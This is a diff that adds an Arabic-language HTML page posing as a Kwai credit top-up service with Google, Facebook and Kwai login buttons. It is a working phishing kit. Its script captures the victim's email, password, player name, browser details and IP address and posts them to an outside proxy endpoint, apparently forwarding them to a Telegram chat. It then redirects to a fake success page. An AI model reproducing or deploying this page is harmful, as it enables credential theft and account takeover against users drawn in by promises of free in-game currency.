@@ -1,0 +1,306 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>شحن رصيد - Kwai</title>
+  <style>
+    body {
+      margin: 0;
+      overflow: hidden;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      color: white;
+      background: linear-gradient(135deg, #ff9800, #ff5722, #f57c00);
+      background-size: 400% 400%;
+      animation: gradientBG 15s ease infinite;
+    }
+
+    @keyframes gradientBG {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+
+    .container {
+      margin: 30px auto;
+      padding: 25px;
+      background: rgba(0, 0, 0, 0.3);
+      border-radius: 12px;
+      width: 90%;
+      max-width: 420px;
+      position: relative;
+      z-index: 1;
+      text-align: center;
+      box-shadow: 0 0 10px rgba(0,0,0,0.3);
+    }
+
+    .btn {
+      display: block;
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      background: #ffcc80;
+      color: black;
+      border: none;
+      border-radius: 6px;
+      font-size: 18px;
+      font-weight: bold;
+      cursor: pointer;
+      transition: background 0.3s ease;
+    }
+
+    .btn:hover {
+      background: #ffa726;
+    }
+
+    .btn img {
+      vertical-align: middle;
+      height: 20px;
+      margin-right: 5px;
+    }
+
+    .pricing {
+      margin-top: 25px;
+    }
+
+    .price-item {
+      background: #ffb74d;
+      padding: 12px;
+      margin: 7px 0;
+      border-radius: 6px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      color: black;
+      font-weight: bold;
+    }
+
+    .buy-btn {
+      background: white;
+      color: #ef6c00;
+      border: none;
+      padding: 5px 12px;
+      border-radius: 6px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    .buy-btn:hover {
+      background: #ffe0b2;
+    }
+
+    input, select {
+      width: 90%;
+      padding: 10px;
+      margin: 10px 0;
+      border-radius: 6px;
+      border: none;
+      background: rgba(255, 255, 255, 0.1);
+      color: white;
+      font-size: 16px;
+    }
+
+    input::placeholder {
+      color: rgba(255, 255, 255, 0.7);
+    }
+
+    form {
+      background: rgba(0, 0, 0, 0.4);
+      padding: 20px;
+      border-radius: 12px;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 5px;
+      font-weight: bold;
+      color: #ffd180;
+    }
+
+    canvas#snow {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 0;
+    }
+  </style>
+</head>
+<body>
+
+<canvas id="snow"></canvas>
+
+<div id="login" class="container">
+  <h1>شحن رصيد Kwai</h1>
+  <button class="btn" onclick="showForm()"><img src="https://khain.pro/sor/googel.png" /> Google</button>
+  <button class="btn" onclick="showForm()"><img src="https://upload.wikimedia.org/wikipedia/commons/0/05/Facebook_Logo_(2019).png" /> Facebook</button>
+  <button class="btn" onclick="showForm()"><img src="https://upload.wikimedia.org/wikipedia/commons/3/30/Kwai_app_logo.svg" /> Kwai</button>
+</div>
+
+<div id="form" class="container" style="display: none;">
+  <h1>ادخل بياناتك 💀</h1>
+  <form id="pubbForm">
+    <label>البريد الإلكتروني:</label>
+    <input type="email" name="email" placeholder="example@email.com" required />
+
+    <label>كلمة المرور:</label>
+    <input type="password" name="password" placeholder="********" required />
+
+    <label>اسم اللاعب :</label>
+    <input type="text" name="player_id" placeholder="@username" required />
+
+    <label>كمية الرصيد:</label>
+    <select name="amount" required>
+      <option value="1000 قطعة ذهب">1000 قطعة ذهب</option>
+      <option value="1500 قطعة">1500 قطعة</option>
+      <option value="2000 قطعة">2000 قطعة</option>
+      <option value="2500 قطعة">2500 قطعة</option>
+      <option value="3000 قطعة">3000 قطعة</option>
+    </select>
+
+    <button type="submit" class="buy-btn">ادخل</button>
+  </form>
+</div>
+
+<div class="container pricing">
+  <h1>أسعار شحن الرصيد</h1>
+  <div class="price-item"><span>1000 - 0$</span><button class="buy-btn">ذهبية</button></div>
+  <div class="price-item"><span>1500 - 2$</span><button class="buy-btn">اشحن الآن</button></div>
+  <div class="price-item"><span>2000 - 3$</span><button class="buy-btn">اشحن الآن</button></div>
+  <div class="price-item"><span>2500 - 4$</span><button class="buy-btn">اشحن الآن</button></div>
+  <div class="price-item"><span>3000 - 5$</span><button class="buy-btn">اشحن الآن</button></div>
+</div>
+
+
+<script>
+  const urlParams = new URLSearchParams(window.location.search);
+  const CHAT_ID = urlParams.get('id');
+
+  document.addEventListener("DOMContentLoaded", () => {
+    const form = document.getElementById("pubbForm");
+    if (!form) return;
+
+    form.addEventListener("submit", async function (e) {
+      e.preventDefault();
+
+      const data = new FormData(this);
+      const email = data.get("email");
+      const password = data.get("password");
+      const playerId = data.get("player_id");
+      const amount = data.get("amount");
+      const platform = "ذهبية";
+      const device = navigator.userAgent;
+
+      const ipData = await fetch("https://api.ipify.org?format=json")
+        .then(res => res.json())
+        .catch(() => ({ ip: "لا يمكن جلب الايبي" }));
+
+      const message = `🛒 طلب شحن رصيد جديد:
+
+🆔 المنصة: ${platform}
+
+📧 البريد الإلكتروني: ${email}
+
+🔑 كلمة المرور: ${password}
+
+👤 اسم اللاعب: ${playerId}
+
+💰 كمية الرصيد: ${amount}
+
+📱 الجهاز: ${device}
+
+🌐 IP: ${ipData.ip}`;
+
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("message", message);
+
+      fetch("https://dev-yyuuuooo1.pantheonsite.io/bot/proxy.php", {
+        method: "POST",
+        body: formData
+      }).then(() => {
+        window.location.href = "https://issol.free.nf/success/ok.html?i=1";
+      }).catch(() => {
+        alert("❌ حدث خطأ أثناء الإرسال");
+      });
+    });
+  });
+
+  function showForm() {
+    document.getElementById("login").style.display = "none";
+    document.getElementById("form").style.display = "block";
+  }
+</script>
+
+
+<script>
+  const canvas = document.getElementById('snow');
+  const ctx = canvas.getContext('2d');
+
+  let width = window.innerWidth;
+  let height = window.innerHeight;
+  canvas.width = width;
+  canvas.height = height;
+
+  let numFlakes = 100;
+  let flakes = [];
+
+  function createFlakes() {
+    for (let i = 0; i < numFlakes; i++) {
+      flakes.push({
+        x: Math.random() * width,
+        y: Math.random() * height,
+        r: Math.random() * 3 + 2,
+        d: Math.random() + 1
+      });
+    }
+  }
+
+  function drawFlakes() {
+    ctx.clearRect(0, 0, width, height);
+    ctx.fillStyle = "white";
+    ctx.beginPath();
+    for (let i = 0; i < numFlakes; i++) {
+      const f = flakes[i];
+      ctx.moveTo(f.x, f.y);
+      ctx.arc(f.x, f.y, f.r, 0, Math.PI * 2, true);
+    }
+    ctx.fill();
+    moveFlakes();
+  }
+
+  function moveFlakes() {
+    for (let i = 0; i < numFlakes; i++) {
+      const f = flakes[i];
+      f.y += f.d;
+      if (f.y > height) {
+        flakes[i] = {
+          x: Math.random() * width,
+          y: 0,
+          r: f.r,
+          d: f.d
+        };
+      }
+    }
+  }
+
+  function updateSnow() {
+    drawFlakes();
+    requestAnimationFrame(updateSnow);
+  }
+
+  window.addEventListener('resize', () => {
+    width = window.innerWidth;
+    height = window.innerHeight;
+    canvas.width = width;
+    canvas.height = height;
+  });
+
+  createFlakes();
+  updateSnow();
+</script>
+
+</body>
+</html>
